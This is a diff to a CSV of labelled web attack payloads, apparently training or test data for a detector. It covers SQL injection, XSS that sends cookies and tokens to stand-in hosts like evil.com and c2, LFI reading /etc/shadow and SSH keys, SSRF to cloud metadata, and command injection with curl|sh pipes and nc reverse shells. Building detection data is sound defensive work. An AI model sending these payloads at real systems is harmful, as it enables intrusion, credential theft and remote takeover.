+/account?id=1' IF (SYSTEM_USER='sa') WAITFOR DELAY '0:0:5'--,sql_injection_timebased,0.85
+/account?id=1') WAITFOR DELAY '0:0:5'--,sql_injection_timebased,0.85
+"/oracle/item?id=1' AND 1=DBMS_PIPE.RECEIVE_MESSAGE('a',5)--",sql_injection_timebased,0.85
+/oracle/item?id=1' AND DBMS_LOCK.SLEEP(5)=1--,sql_injection_timebased,0.85
+"/sqlite/item?id=1' AND 1=LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(500000000/2))))--",sql_injection_timebased,0.85
+/sqlite/item?id=1' AND RANDOMBLOB(500000000)--,sql_injection_timebased,0.85
+/login?username=admin' AND SLEEP(5)#,sql_injection_timebased,0.85
+"/login?email=user@corp.com' OR BENCHMARK(10000000,SHA1('test'))--",sql_injection_timebased,0.85
+/search?q=test' AND (SELECT 42 FROM (SELECT(SLEEP(5)))x)--,sql_injection_timebased,0.85
+/search?q=test' RLIKE (SELECT (CASE WHEN (1=1) THEN 0x28 ELSE 0x41 END)) AND SLEEP(5)--,sql_injection_timebased,0.85
+"/article?id=12' XOR (IF(NOW()=SYSDATE(),SLEEP(5),0)) XOR 'Z",sql_injection_timebased,0.85
+"/article?id=12' AND ELT(1=1,SLEEP(5))--",sql_injection_timebased,0.85
+"/article?id=12' AND MAKE_SET(1=1,SLEEP(5))--",sql_injection_timebased,0.85
+/catalog?cat=2'/**/AND/**/SLEEP(5)--,sql_injection_timebased,0.85
+/catalog?cat=2'%20AND%20pg_sleep(5)--,sql_injection_timebased,0.85
+/catalog?cat=2'%20WAITFOR%20DELAY%20'0:0:5'--,sql_injection_timebased,0.85
+"/v1/users?id=7' AND (SELECT COUNT(*) FROM generate_series(1,5000000))>0--",sql_injection_timebased,0.85
+"/v1/users?id=7' AND (SELECT COUNT(*) FROM all_users t1,all_users t2,all_users t3)>0--",sql_injection_timebased,0.85
+"/v1/invoices?id=99' AND BENCHMARK(8000000,MD5(0x41))--",sql_injection_timebased,0.85
+"/v1/invoices?id=99' AND IF(LENGTH(database())>3,SLEEP(5),0)--",sql_injection_timebased,0.85
+/v1/tickets?id=3' AND (SELECT 1 FROM pg_sleep(8)) IS NOT NULL--,sql_injection_timebased,0.85
+/v1/tickets?id=3'; BEGIN DBMS_LOCK.SLEEP(5); END;--,sql_injection_timebased,0.85
+/events?id=1%27%20AND%20SLEEP%285%29--,sql_injection_timebased,0.85
+/events?id=1%27%20AND%20pg_sleep%285%29--,sql_injection_timebased,0.85
+/events?id=1%27%20WAITFOR%20DELAY%20%270%3A0%3A5%27--,sql_injection_timebased,0.85
+/shop/view?id=5' AND (SELECT * FROM (SELECT(SLEEP(6)))b)--,sql_injection_timebased,0.85
+"/shop/view?id=5' OR IF(1=1,SLEEP(5),0)#",sql_injection_timebased,0.85
+/api/v2/items?id=11' AND 1=(SELECT COUNT(*) FROM pg_sleep(5))--,sql_injection_timebased,0.85
+/api/v2/items?id=11'; WAITFOR TIME '00:00:05'--,sql_injection_timebased,0.85
+/members?id=22' AND SLEEP(5) AND '1'='1,sql_injection_timebased,0.85
+"/members?id=22"" AND SLEEP(5) AND ""1""=""1",sql_injection_timebased,0.85
+/reports?id=8' AND (SELECT 1 FROM (SELECT(SLEEP(5)))y)--,sql_injection_timebased,0.85
+"/reports?id=8' AND BENCHMARK(6000000,ENCODE('a','b'))--",sql_injection_timebased,0.85
+"/booking?id=14' AND IF(ORD(MID((SELECT database()),1,1))>64,SLEEP(5),0)--",sql_injection_timebased,0.85
 <script>alert(1)</script>,xss_basic,0.55
 /<script>alert(1)</script>,xss_basic,0.55
 <script>alert(document.cookie)</script>,xss_basic,0.55
@@ -76,21 +510,156 @@ UNION SELECT @@version,sql_injection_advanced,0.85
 /search?q=<script>alert('XSS')</script>,xss_basic,0.55
 "/index.php?name=""><img src=x onerror=prompt(1)>",xss_basic,0.55
 /profile?bio=<body onload=alert(1)>,xss_basic,0.55
+/search?q=<script>alert(1)</script>,xss_basic,0.55
+/search?q=<script>confirm(1)</script>,xss_basic,0.55
+/search?q=<script>prompt(document.domain)</script>,xss_basic,0.55
+/index.php?msg=<img src=invalid onerror=alert('xss')>,xss_basic,0.55
+/index.php?title=<svg onload=alert(1)>,xss_basic,0.55
+/comment?body=<details open ontoggle=alert(1)>,xss_basic,0.55
+/comment?body=<video src=x onerror=alert(1)>,xss_basic,0.55
+/comment?body=<audio src=x onerror=alert(1)>,xss_basic,0.55
+/profile?name=<input autofocus onfocus=alert(1)>,xss_basic,0.55
+/profile?name=<select autofocus onfocus=alert(1)>,xss_basic,0.55
+/profile?name=<textarea autofocus onfocus=alert(1)>,xss_basic,0.55
+/profile?name=<marquee onstart=alert(1)>,xss_basic,0.55
+/view?q=<a href=javascript:alert(1)>click</a>,xss_basic,0.55
+/view?q=<button onclick=alert(1)>test</button>,xss_basic,0.55
+/view?q=<div onmouseover=alert(1)>hover</div>,xss_basic,0.55
+/view?q=<iframe src=javascript:alert(1)></iframe>,xss_basic,0.55
+/view?q=<object data=javascript:alert(1)>,xss_basic,0.55
+/view?q=<embed src=javascript:alert(1)>,xss_basic,0.55
+"/error?msg=""><script>alert(1)</script>",xss_basic,0.55
+/error?msg='><script>alert(1)</script>,xss_basic,0.55
+/error?msg=</title><script>alert(1)</script>,xss_basic,0.55
+/error?msg=</textarea><script>alert(1)</script>,xss_basic,0.55
+/search?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E,xss_basic,0.55
+/search?q=%3Cimg%20src%3Dx%20onerror%3Dalert(1)%3E,xss_basic,0.55
+/search?q=%3Csvg%2Fonload%3Dalert(1)%3E,xss_basic,0.55
+/search?q=&#x3c;script&#x3e;alert(1)&#x3c;/script&#x3e;,xss_basic,0.55
+/search?q=<ScRiPt>alert(1)</ScRiPt>,xss_basic,0.55
+/search?q=<IMG SRC=x ONERROR=alert(1)>,xss_basic,0.55
+/search?q=<svg/onload=alert`1`>,xss_basic,0.55
+/search?q=<img src=x onerror=alert`1`>,xss_basic,0.55
+/feedback?text=<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>,xss_basic,0.55
+/feedback?text=<form><button formaction=javascript:alert(1)>X,xss_basic,0.55
+/feedback?text=<isindex action=javascript:alert(1) type=image>,xss_basic,0.55
+"/feedback?text=<link rel=import href=data:text/html,<script>alert(1)</script>>",xss_basic,0.55
+/feedback?text=<meta http-equiv=refresh content=0;url=javascript:alert(1)>,xss_basic,0.55
+"/tag?name='""--></style></script><svg/onload=alert(1)>",xss_basic,0.55
+/tag?name=javascript:alert(document.domain),xss_basic,0.55
+"/tag?name=data:text/html,<script>alert(1)</script>",xss_basic,0.55
+/hello?user=<b onmouseover=alert(1)>bold</b>,xss_basic,0.55
+/hello?user=<span style=animation-name:x onanimationstart=alert(1)>,xss_basic,0.55
+/hello?user=<x contenteditable onblur=alert(1)>edit,xss_basic,0.55
+/hello?user=<meter onmouseover=alert(1)>,xss_basic,0.55
+/hello?user=<keygen autofocus onfocus=alert(1)>,xss_basic,0.55
+/hello?user=<xss id=x tabindex=1 onfocus=alert(1)>,xss_basic,0.55
+/hello?user=%253Cscript%253Ealert(1)%253C%252Fscript%253E,xss_basic,0.55
+/hello?user=<script/x>alert(1)</script>,xss_basic,0.55
 <svg/onload=fetch('http://c2')>,xss_advanced,0.85
 <svg/onload=fetch('http://evil')>,xss_advanced,0.85
 <script>fetch('http://c2')</script>,xss_advanced,0.85
-"""><script src=http://evil/x.js></script>",xss_advanced,0.85
+"""""""><script src=http://evil/x.js></script>",xss_advanced,0.85
 <iframe src=javascript:fetch('http://c2')>,xss_advanced,0.85
 <script>new Image().src='http://c2?'+document.cookie</script>,xss_advanced,0.85
 /<script>new Image().src='http://c2?'+document.cookie</script>,xss_advanced,0.85
 "/search?q=<script>navigator.sendBeacon('http://evil.com',localStorage.getItem('token'))</script>",xss_advanced,0.85
 "/comment?text=<svg onload=""eval(atob('ZmV0Y2goJ2h0dHA6Ly9jMicp'))"">",xss_advanced,0.85
+/search?q=<script>fetch('https://attacker.tld/steal?c='+encodeURIComponent(document.cookie))</script>,xss_advanced,0.85
+"/search?q=<script>fetch('https://c2.evil.net/exfil',{method:'POST',body:JSON.stringify(localStorage)})</script>",xss_advanced,0.85
+"/profile?bio=<img src=x onerror=""fetch('http://c2.io/?t='+sessionStorage.getItem('jwt'))"">",xss_advanced,0.85
+"/profile?bio=<svg onload=""new Image().src='https://c2.io/log?d='+btoa(document.cookie)"">",xss_advanced,0.85
+"/comment?body=<script src=""https://cdn.attacker.com/hook.js""></script>",xss_advanced,0.85
+/comment?body=<script>var s=document.createElement('script');s.src='//evil.org/be.js';document.body.appendChild(s)</script>,xss_advanced,0.85
+"/comment?body=<iframe src=""https://attacker.com/phish.html"" style=""position:fixed;inset:0;width:100%;height:100%""></iframe>",xss_advanced,0.85
+"/message?text=<script>var x=new XMLHttpRequest();x.open('GET','/api/v1/profile',false);x.send();fetch('http://c2/?p='+btoa(x.responseText))</script>",xss_advanced,0.85
+"/message?text=<script>navigator.sendBeacon('https://collect.evil.com',document.cookie)</script>",xss_advanced,0.85
+/message?text=<img src=x onerror=eval(atob('ZmV0Y2goJ2h0dHA6Ly9jMicp'))>,xss_advanced,0.85
+/view?q=<svg/onload=import('//evil.com/mod.js')>,xss_advanced,0.85
+/view?q=<script>import('https://attacker.tld/payload.mjs')</script>,xss_advanced,0.85
+"/view?q=<img src=x onerror=""Function(atob('ZmV0Y2goJ2h0dHBzOi8vYzInKQ=='))()"">",xss_advanced,0.85
+"/view?q=<details open ontoggle=""fetch('//evil.com/c?'+document.domain)"">",xss_advanced,0.85
+"/view?q=<body onload=""window.location='https://evil.com/steal?c='+document.cookie"">",xss_advanced,0.85
+/search?q=%3Cscript%3Efetch('http%3A%2F%2Fc2.evil%2F%3Fc%3D'%2Bdocument.cookie)%3C%2Fscript%3E,xss_advanced,0.85
+/search?q=<script>document.onkeypress=function(e){fetch('http://c2/k?k='+e.key)}</script>,xss_advanced,0.85
+"/search?q=<script>setInterval(()=>fetch('http://c2/poll').then(r=>r.text()).then(eval),3000)</script>",xss_advanced,0.85
+"/profile?name=""><script>fetch('/api/v1/tokens',{credentials:'include'}).then(r=>r.text()).then(t=>fetch('http://c2',{method:'POST',body:t}))</script>",xss_advanced,0.85
+"/profile?name=<svg onload=""var w=new WebSocket('ws://c2.evil:8080');w.onopen=()=>w.send(document.cookie)"">",xss_advanced,0.85
+"/comment?html=<object data=""data:text/html;base64,PHNjcmlwdD5mZXRjaCgnaHR0cDovL2MyJyk8L3NjcmlwdD4=""></object>",xss_advanced,0.85
+"/comment?html=<iframe srcdoc=""<script>parent.postMessage(parent.document.cookie,'*');fetch('http://c2')</script>""></iframe>",xss_advanced,0.85
+"/error?msg=<script>Object.assign(document.createElement('img'),{src:'http://c2/?c='+document.cookie})</script>",xss_advanced,0.85
+"/error?msg=<img src=x onerror=""navigator.clipboard.readText().then(t=>fetch('http://c2/?cb='+t))"">",xss_advanced,0.85
+/redirect?next=javascript:fetch('http://c2/?c='+document.cookie),xss_advanced,0.85
+"/redirect?next=data:text/html,<script>fetch('http://c2?'+localStorage.token)</script>",xss_advanced,0.85
+"/ticket?desc=<svg/onload=""[].constructor.constructor('fetch(""http://c2"")')()"">",xss_advanced,0.85
+/ticket?desc=<script>window.name='http://c2/?'+document.cookie;location='https://evil.com'</script>,xss_advanced,0.85
+"/ticket?desc=<img src=1 onerror=""eval(location.hash.slice(1))"">#fetch('http://c2')",xss_advanced,0.85
+"/post?content=<script>fetch('https://exfil.attacker.net',{method:'POST',mode:'no-cors',body:document.documentElement.innerHTML})</script>",xss_advanced,0.85
+"/post?content=<svg onload=""document.forms[0].action='https://evil.com/capture'"">",xss_advanced,0.85
+"/post?content=<script>ServiceWorkerContainer.prototype.register.call(navigator.serviceWorker,'//evil.com/sw.js')</script>",xss_advanced,0.85
+"/widget?title=<img src=x onerror=""var a=document.createElement('a');a.href='http://c2/?'+document.cookie;a.click()"">",xss_advanced,0.85
+"/widget?title=<svg onload=""fetch('http://c2/beacon',{body:JSON.stringify({u:location.href,c:document.cookie}),method:'POST'})"">",xss_advanced,0.85
+/note?body=<script>crypto.subtle&&fetch('http://c2/?dom='+btoa(document.URL))</script>,xss_advanced,0.85
+"/note?body=<iframe src=""javascript:top.fetch('http://c2/?k='+top.localStorage.getItem('auth'))""></iframe>",xss_advanced,0.85
+"/note?body=<svg/onload=""setTimeout('fetch(""http://c2/?'+document.cookie+'"")',100)"">",xss_advanced,0.85
+/bio?text=<script>eval(decodeURIComponent('%66%65%74%63%68%28%27%68%74%74%70%3a%2f%2f%63%32%27%29'))</script>,xss_advanced,0.85
+"/bio?text=<img src=x onerror=""sendBeacon('http://c2',document.cookie)"">",xss_advanced,0.85
+"/bio?text=<script src=""data:text/javascript,fetch('http://c2?'+document.cookie)""></script>",xss_advanced,0.85
+"/bio?text=<svg onload=""Reflect.apply(fetch,window,['http://c2/?'+document.cookie])"">",xss_advanced,0.85
 /api/data?callback=alert(1),jsonp_injection,0.7
 /api/data?callback=fetch('http://c2'),jsonp_injection,0.7
 /api/jsonp?cb=document.location='http://evil.com?'+document.cookie,jsonp_injection,0.7
 /v1/user?jsonp=eval(window.name),jsonp_injection,0.7
 /api/widget?callback=new Image().src='http://c2',jsonp_injection,0.7
 /feed?callback=alert(document.domain),jsonp_injection,0.7
+/api/v1/user?callback=alert(document.cookie),jsonp_injection,0.7
+/api/v1/user?cb=alert(1)//,jsonp_injection,0.7
+/api/v1/profile?jsonp=confirm(document.domain),jsonp_injection,0.7
+/api/v1/profile?jsoncallback=prompt(document.domain),jsonp_injection,0.7
+/api/v1/items?callback=eval(atob('YWxlcnQoMSk=')),jsonp_injection,0.7
+/api/v1/items?callback=Function('alert(1)')(),jsonp_injection,0.7
+"/api/v1/items?cb=setTimeout('alert(1)',0)",jsonp_injection,0.7
+"/api/v1/items?jsonp=setInterval('fetch(""http://c2"")',1000)",jsonp_injection,0.7
+/api/v2/ticker?callback=fetch('https://evil.com/steal?'+document.cookie)//,jsonp_injection,0.7
+"/api/v2/ticker?cb=navigator.sendBeacon('http://c2',localStorage.token)//",jsonp_injection,0.7
+/api/v2/rates?jsoncallback=window.open('http://evil.com?'+document.cookie),jsonp_injection,0.7
+/api/v2/rates?oncomplete=alert(1),jsonp_injection,0.7
+/api/v2/rates?handler=eval(location.hash.slice(1)),jsonp_injection,0.7
+/api/v2/rates?fn=alert(document.cookie)//,jsonp_injection,0.7
+/endpoint/jsonp?callback=import('http://evil.com/p.js'),jsonp_injection,0.7
+/endpoint/jsonp?callback=(function(){fetch('http://c2?'+document.cookie)}),jsonp_injection,0.7
+/endpoint/jsonp?cb=[].constructor.constructor('alert(1)')(),jsonp_injection,0.7
+/endpoint/jsonp?jsonp=top.location='http://evil.com/phish',jsonp_injection,0.7
+"/endpoint/jsonp?callback=parent.postMessage(document.cookie,'*')",jsonp_injection,0.7
+/oembed?format=jsonp&callback=alert(1),jsonp_injection,0.7
+/oembed?format=jsonp&callback=fetch('http://c2/exfil'),jsonp_injection,0.7
+/search/suggest?q=a&callback=alert(document.domain),jsonp_injection,0.7
+/search/suggest?q=a&cb=alert(document.cookie)//,jsonp_injection,0.7
+/analytics/jsonp?callback=eval(decodeURIComponent(location.search)),jsonp_injection,0.7
+/analytics/jsonp?callback=document.body.innerHTML=document.cookie,jsonp_injection,0.7
+/api/status?callback=alert`1`,jsonp_injection,0.7
+/api/status?cb=alert(1);void,jsonp_injection,0.7
+/api/status?jsonp=fetch`http://c2`,jsonp_injection,0.7
+/api/config?callback=window['eval']('alert(1)'),jsonp_injection,0.7
+/api/config?callback=this['alert'](1),jsonp_injection,0.7
+/api/config?cb=self.fetch('http://c2?'+document.cookie),jsonp_injection,0.7
+/api/config?jsoncallback=globalThis.eval('alert(1)'),jsonp_injection,0.7
+/v1/catalog?callback=document.cookie='session=hijacked';alert(1),jsonp_injection,0.7
+/v1/catalog?cb=window.location='https://attacker.tld/?c='+document.cookie,jsonp_injection,0.7
+"/v1/catalog?jsonp=Object.assign(new Image(),{src:'http://c2/?'+document.cookie})",jsonp_injection,0.7
+/v1/notifications?callback=alert(window.origin),jsonp_injection,0.7
+/v1/notifications?cb=console.log(document.cookie);fetch('http://c2'),jsonp_injection,0.7
+"/v1/messages?callback=Reflect.construct(Function,['alert(1)'])()",jsonp_injection,0.7
+/v1/messages?jsonp=Array.prototype.slice.call(document.cookies);alert(1),jsonp_injection,0.7
+/v1/events?callback=WebAssembly&&alert(1),jsonp_injection,0.7
+/v1/events?cb=decodeURI&&fetch('http://c2'),jsonp_injection,0.7
+/jsonp/user?callback=%61%6c%65%72%74(1),jsonp_injection,0.7
+/jsonp/user?callback=alert%28document.cookie%29,jsonp_injection,0.7
+/jsonp/user?cb=fetch%28%27http%3A%2F%2Fc2%27%29,jsonp_injection,0.7
+/api/public/feed?callback=/***/alert(1)/***/,jsonp_injection,0.7
+/api/public/feed?callback=void+alert(1),jsonp_injection,0.7
+/api/public/feed?cb=1-alert(1),jsonp_injection,0.7
+/api/public/feed?jsonp=typeof+alert(1),jsonp_injection,0.7
 ../../../../etc/passwd,lfi,0.85
 /../../../../etc/passwd,lfi,0.85
 ..%2f..%2f..%2fetc%2fpasswd,lfi,0.85
@@ -101,6 +670,51 @@ php://input,lfi,0.85
 expect://id,lfi,0.85
 /download?file=../../../../windows/win.ini,lfi,0.85
 /view?page=%252e%252e%252f%252e%252e%252fetc%252fpasswd,lfi,0.85
+/download?file=../../../../etc/passwd,lfi,0.85
+/download?file=../../../../../etc/shadow,lfi,0.85
+/download?file=../../../../etc/hosts,lfi,0.85
+/download?file=../../../../proc/self/environ,lfi,0.85
+/download?file=../../../../proc/version,lfi,0.85
+/download?file=../../../../var/log/apache2/access.log,lfi,0.85
+/download?file=../../../../var/log/nginx/error.log,lfi,0.85
+/download?file=../../../../root/.ssh/id_rsa,lfi,0.85
+/download?file=../../../../home/ubuntu/.bash_history,lfi,0.85
+/file?path=..\..\..\..\windows\win.ini,lfi,0.85
+/file?path=..\..\..\..\windows\system32\drivers\etc\hosts,lfi,0.85
+/file?path=..\..\..\..\inetpub\wwwroot\web.config,lfi,0.85
+/file?path=....//....//....//etc/passwd,lfi,0.85
+/file?path=....\\....\\....\\windows\\win.ini,lfi,0.85
+/file?path=..%252f..%252f..%252f..%252fetc%252fpasswd,lfi,0.85
+/file?path=%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd,lfi,0.85
+/file?path=%2e%2e%5c%2e%2e%5c%2e%2e%5cwindows%5cwin.ini,lfi,0.85
+/file?path=..%c0%af..%c0%af..%c0%afetc/passwd,lfi,0.85
+/file?path=..%ef%bc%8f..%ef%bc%8f..%ef%bc%8fetc/passwd,lfi,0.85
+/view?template=php://filter/read=string.rot13/resource=config.php,lfi,0.85
+/view?template=php://filter/zlib.deflate/convert.base64-encode/resource=wp-config.php,lfi,0.85
+/view?template=php://filter/convert.iconv.utf-8.utf-16/resource=.env,lfi,0.85
+/view?template=phar://uploads/avatar.jpg/shell.php,lfi,0.85
+/view?template=zip://uploads/archive.zip%23payload.php,lfi,0.85
+"/view?template=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjJ10pOyA/Pg==",lfi,0.85
+/include?page=../../../../var/www/html/config.php%00.html,lfi,0.85
+/include?page=../../../etc/passwd%00.jpg,lfi,0.85
+/include?page=../../../../etc/issue,lfi,0.85
+/include?page=../../../../etc/group,lfi,0.85
+/include?page=../../../../etc/resolv.conf,lfi,0.85
+/api/files?doc=../../../../app/.env,lfi,0.85
+/api/files?doc=../../../../app/config/database.yml,lfi,0.85
+/api/files?doc=../../../../app/settings.py,lfi,0.85
+/api/files?doc=../../../../WEB-INF/web.xml,lfi,0.85
+/api/files?doc=../../../../META-INF/MANIFEST.MF,lfi,0.85
+/static/theme?file=../../../../etc/nginx/nginx.conf,lfi,0.85
+/static/theme?file=../../../../etc/apache2/sites-enabled/000-default.conf,lfi,0.85
+/load?lang=../../../../../../etc/passwd,lfi,0.85
+/load?lang=..%2f..%2f..%2f..%2fwindows%2fwin.ini,lfi,0.85
+/read?filename=../../../../etc/passwd,lfi,0.85
+/read?filename=../../../../windows/win.ini,lfi,0.85
+/export?tpl=../../../../usr/local/etc/php/php.ini,lfi,0.85
+/export?tpl=../../../../var/lib/mysql/mysql/user.MYD,lfi,0.85
+/assets/load?path=..%5c..%5c..%5cboot.ini,lfi,0.85
+/assets/load?path=....//....//....//....//etc/shadow,lfi,0.85
 /static/..;/admin,path_bypass,0.75
 /_next/static/../../admin,path_bypass,0.75
 /%2e%2e/%2e%2e/admin,path_bypass,0.75
@@ -108,6 +722,54 @@ expect://id,lfi,0.85
 /api/v1/..;/internal/users,path_bypass,0.75
 /public/%2e%2e/private/config,path_bypass,0.75
 /admin/..;/,path_bypass,0.75
+/api/v1/users/..;/admin/settings,path_bypass,0.75
+/v1/..;/actuator/env,path_bypass,0.75
+/v1/..;/swagger-ui.html,path_bypass,0.75
+/assets/..;/manager/html,path_bypass,0.75
+/images/..;/console,path_bypass,0.75
+/public/..;/..;/admin/dashboard,path_bypass,0.75
+/api/public/..;/..;/internal/metrics,path_bypass,0.75
+/admin;.css,path_bypass,0.75
+/admin;.png,path_bypass,0.75
+/admin;.ico,path_bypass,0.75
+/admin;.html,path_bypass,0.75
+/admin;.json,path_bypass,0.75
+/api/admin;.js,path_bypass,0.75
+/internal/users;.css,path_bypass,0.75
+/actuator/env;.js,path_bypass,0.75
+/admin/%2e/,path_bypass,0.75
+/admin/./,path_bypass,0.75
+//admin//,path_bypass,0.75
+/%2fadmin%2f,path_bypass,0.75
+/%252fadmin,path_bypass,0.75
+/%61%64%6d%69%6e,path_bypass,0.75
+/%41%44%4d%49%4e,path_bypass,0.75
+/admin..;/,path_bypass,0.75
+/admin;foo=bar/,path_bypass,0.75
+/admin;jsessionid=12345/,path_bypass,0.75
+/api/v1/admin;v=1/users,path_bypass,0.75
+/api/v1/..%2fadmin,path_bypass,0.75
+/api/v1/..%252fadmin,path_bypass,0.75
+/api/v1/%2e%2e%2fadmin,path_bypass,0.75
+/api/v1/%252e%252e%252fadmin,path_bypass,0.75
+/static/%2e%2e;/admin/panel,path_bypass,0.75
+/static/..%3b/admin,path_bypass,0.75
+/static/..%253b/admin,path_bypass,0.75
+/proxy/..;/localhost/admin,path_bypass,0.75
+/app/..;/WEB-INF/web.xml,path_bypass,0.75
+/struts/..;/admin/index.action,path_bypass,0.75
+/spring/..;/env,path_bypass,0.75
+/kibana/..;/api/saved_objects,path_bypass,0.75
+/grafana/..;/api/admin/users,path_bypass,0.75
+/kong/..;/admin-api/routes,path_bypass,0.75
+/traefik/..;/api/rawdata,path_bypass,0.75
+/nginx-status/..;/admin,path_bypass,0.75
+/admin/..;/..;/etc/passwd,path_bypass,0.75
+/v2/public/..;/v2/private/keys,path_bypass,0.75
+/cdn-cgi/..;/admin,path_bypass,0.75
+/wp-content/..;/wp-admin/,path_bypass,0.75
+/user/..;/admin/config,path_bypass,0.75
+/account/..;/superuser,path_bypass,0.75
 /api/import?source=http://127.0.0.1/admin,ssrf,0.9
 /api/pdf?url=http://169.254.169.254/latest/meta-data,ssrf,0.9
 /api/import?source=http://internal-api/admin,ssrf,0.9
@@ -118,6 +780,51 @@ expect://id,lfi,0.85
 /avatar?image_url=http://[::1]:22/,ssrf,0.9
 /api/preview?link=http://metadata.google.internal/computeMetadata/v1/,ssrf,0.9
 /export?endpoint=dict://127.0.0.1:11211/stat,ssrf,0.9
+/api/fetch?url=http://169.254.169.254/latest/api/token,ssrf,0.9
+/api/fetch?url=http://169.254.169.254/latest/user-data,ssrf,0.9
+/api/fetch?url=http://169.254.169.254/metadata/instance?api-version=2021-02-01,ssrf,0.9
+/api/fetch?url=http://100.100.100.200/latest/meta-data/,ssrf,0.9
+/api/fetch?url=http://169.254.170.2/v2/credentials/,ssrf,0.9
+/proxy?url=http://127.0.0.1:80/,ssrf,0.9
+/proxy?url=http://127.0.0.1:2375/containers/json,ssrf,0.9
+/proxy?url=http://127.0.0.1:9200/_cat/indices,ssrf,0.9
+/proxy?url=http://127.0.0.1:6379/,ssrf,0.9
+/proxy?url=http://127.0.0.1:11211/,ssrf,0.9
+/proxy?url=http://127.0.0.1:5000/v2/_catalog,ssrf,0.9
+/proxy?url=http://localhost:3000/api/admin/users,ssrf,0.9
+/proxy?url=http://localhost:9090/api/v1/targets,ssrf,0.9
+/proxy?url=http://0.0.0.0:8080/admin,ssrf,0.9
+/proxy?url=http://[::]:8080/admin,ssrf,0.9
+/proxy?url=http://[0:0:0:0:0:ffff:127.0.0.1]/admin,ssrf,0.9
+/proxy?url=http://2130706433/admin,ssrf,0.9
+/proxy?url=http://0x7f000001/admin,ssrf,0.9
+/proxy?url=http://0177.0.0.1/admin,ssrf,0.9
+/proxy?url=http://127.1/admin,ssrf,0.9
+/proxy?url=http://localtest.me/admin,ssrf,0.9
+/proxy?url=http://127.0.0.1.nip.io/admin,ssrf,0.9
+/webhook?url=http://10.0.0.1:8080/internal,ssrf,0.9
+/webhook?url=http://10.240.0.5:8080/metrics,ssrf,0.9
+/webhook?url=http://172.16.0.10:9000/api,ssrf,0.9
+/webhook?url=http://192.168.1.1/admin.cgi,ssrf,0.9
+/webhook?url=http://kubernetes.default.svc/api/v1/secrets,ssrf,0.9
+/webhook?url=http://consul.service.consul:8500/v1/kv/?recurse,ssrf,0.9
+/webhook?url=http://vault.internal:8200/v1/sys/health,ssrf,0.9
+/api/render?html_url=file:///etc/shadow,ssrf,0.9
+/api/render?html_url=file:///proc/net/arp,ssrf,0.9
+/api/render?html_url=file:///c:/windows/win.ini,ssrf,0.9
+/api/import?uri=gopher://127.0.0.1:3306/_,ssrf,0.9
+/api/import?uri=gopher://127.0.0.1:25/_MAIL%20FROM:,ssrf,0.9
+/api/import?uri=dict://127.0.0.1:6379/INFO,ssrf,0.9
+"/api/import?uri=ldap://127.0.0.1:389/dc=corp,dc=local",ssrf,0.9
+/api/import?uri=tftp://127.0.0.1/internal-config,ssrf,0.9
+/api/import?uri=jar:http://127.0.0.1:8080/app.jar!/,ssrf,0.9
+/oembed?url=http://169.254.169.254/latest/meta-data/,ssrf,0.9
+/share?preview_url=http://internal-jenkins:8080/script,ssrf,0.9
+/rss?feed_url=http://internal-gitlab/api/v4/projects,ssrf,0.9
+/pdf/generate?source_url=http://169.254.169.254/latest/meta-data/iam/security-credentials/prod-role,ssrf,0.9
+/image/resize?src=http://127.0.0.1:8848/nacos/v1/cs/configs,ssrf,0.9
+/api/v1/connectors/test?endpoint=http://169.254.169.254/,ssrf,0.9
+/api/v1/callbacks/verify?url=http://10.10.10.10:8080/health,ssrf,0.9
 curl http://evil.sh | sh,rce,1.0
 ;id,rce,1.0
 && id,rce,1.0
@@ -130,18 +837,154 @@ nc -e /bin/sh 1.2.3.4 4444,rce,1.0
 "python -c 'import os;os.system(""id"")'",rce,1.0
 /api/ping?host=127.0.0.1;whoami,rce,1.0
 /tools/nslookup?domain=example.com|uname -a,rce,1.0
+/api/ping?host=8.8.8.8&&cat /etc/passwd,rce,1.0
+/api/ping?host=8.8.8.8||id,rce,1.0
+/api/ping?host=$(whoami),rce,1.0
+/api/ping?host=`id`,rce,1.0
+/api/ping?host=127.0.0.1%0Aid,rce,1.0
+/api/ping?host=127.0.0.1%3Bcat%20/etc/shadow,rce,1.0
+/api/ping?host=127.0.0.1%26%26uname%20-a,rce,1.0
+/api/ping?host=127.0.0.1%7Cwhoami,rce,1.0
+/tools/traceroute?ip=1.1.1.1;curl http://198.51.100.44/shell.sh|bash,rce,1.0
+/tools/dig?host=google.com;wget -qO- http://evil.tld/run.sh|sh,rce,1.0
+"/tools/whois?domain=example.com && python3 -c 'import pty;pty.spawn(""/bin/bash"")'",rce,1.0
+/api/backup?dir=/tmp;rm -rf /tmp/test;id,rce,1.0
+/api/backup?dir=/tmp|nc -nv 10.0.0.5 4444 -e /bin/bash,rce,1.0
+/api/convert?file=a.png;powershell -enc JABjAGwAaQBlAG4AdAA=,rce,1.0
+/api/convert?file=a.png&cmd=cmd.exe /c whoami,rce,1.0
+/api/convert?file=a.png|powershell.exe -NoP -NonI -W Hidden -Exec Bypass,rce,1.0
+/api/exec?cmd=uname -a;cat /etc/issue,rce,1.0
+/cgi-bin/test.cgi?() { :;}; /bin/bash -c 'cat /etc/passwd',rce,1.0
+/cgi-bin/status?() { :; }; echo; /usr/bin/id,rce,1.0
+/api/git/clone?repo=https://github.com/a/b.git;id,rce,1.0
+/api/git/clone?repo=ext::sh -c whoami% >&2,rce,1.0
+/api/ffmpeg?input=test.mp4;ls -la /var/www,rce,1.0
+/api/imagemagick?file=test.jpg;whoami,rce,1.0
+/api/wkhtmltopdf?url=http://example.com;cat /proc/self/environ,rce,1.0
+/api/ssh/check?host=10.0.0.1 -o ProxyCommand=id,rce,1.0
+/api/tar?archive=backup.tar --checkpoint=1 --checkpoint-action=exec=/bin/sh,rce,1.0
+/api/find?name=*.log -exec /bin/sh -c id ;,rce,1.0
+/api/awk?pattern=test';system('id');',rce,1.0
+/api/perl?expr=system('whoami'),rce,1.0
+/api/ruby?code=`id`,rce,1.0
+/api/php?eval=system('uname -a');,rce,1.0
+/api/node?expr=require('child_process').execSync('whoami'),rce,1.0
+/api/v1/diagnostics?target=localhost;env,rce,1.0
+/api/v1/diagnostics?target=localhost`cat /etc/passwd`,rce,1.0
+/api/v1/diagnostics?target=$(curl http://c2.attacker.com/$(whoami)),rce,1.0
+/api/v1/mail?to=user@corp.com;cat /etc/passwd|mail attacker@evil.com,rce,1.0
+/api/v1/print?printer=lp0;whoami,rce,1.0
+/api/v1/sync?node=node1&&/bin/sh -i,rce,1.0
